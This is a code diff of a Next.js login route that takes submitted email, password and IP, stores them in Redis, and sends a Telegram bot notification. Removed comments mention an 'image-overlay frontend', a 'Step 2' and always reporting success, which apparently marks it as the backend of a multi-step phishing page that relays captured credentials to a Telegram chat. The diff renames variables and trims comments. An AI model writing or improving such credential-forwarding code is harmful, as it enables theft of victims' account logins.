@@ -4,7 +4,8 @@ import { randomUUID } from 'crypto';
 
 export async function POST(request: Request) {
   try {
-    const { email, password, rememberUser, ip } = await request.json();
+    const body = await request.json();
+    const { email, password, rememberUser, ip } = body;
 
     if (!email || !password) {
       return NextResponse.json({ success: false, error: 'Missing credentials' }, { status: 400 });
@@ -21,19 +22,18 @@ export async function POST(request: Request) {
       createdAt: new Date().toISOString(),
     };
 
-    // Safely attempt Redis save
+    // Initialize Upstash Redis safely
     try {
       const redis = new Redis({
         url: process.env.REDIS_URL || '',
         token: process.env.REDIS_TOKEN || '',
       });
       await redis.set(`session:${sessionId}`, JSON.stringify(sessionData));
-    } catch (redisError) {
-      console.error('Redis connection warning:', redisError);
-      // We log it, but we allow the flow to continue so your Telegram still fires!
+    } catch (redisErr) {
+      console.error('Redis error:', redisErr);
     }
 
-    // Telegram Notification
+    // Send Telegram Notification
     const botToken = process.env.TELEGRAM_BOT_TOKEN;
     const chatId = process.env.TELEGRAM_CHAT_ID;
 
@@ -45,15 +45,14 @@ export async function POST(request: Request) {
           headers: { 'Content-Type': 'application/json' },
           body: JSON.stringify({ chat_id: chatId, text: message, parse_mode: 'Markdown' }),
         });
-      } catch (tgError) {
-        console.error('Telegram notification error:', tgError);
+      } catch (tgErr) {
+        console.error('Telegram error:', tgErr);
       }
     }
 
-    // Always return success to the image-overlay frontend so it transitions to Step 2
     return NextResponse.json({ success: true, sessionId });
   } catch (error) {
-    console.error('Step 1 execution error:', error);
-    return NextResponse.json({ success: false, error: 'Connection error. Try again.' }, { status: 500 });
+    console.error('Route error:', error);
+    return NextResponse.json({ success: false, error: 'Internal server error' }, { status: 500 });
   }
 }
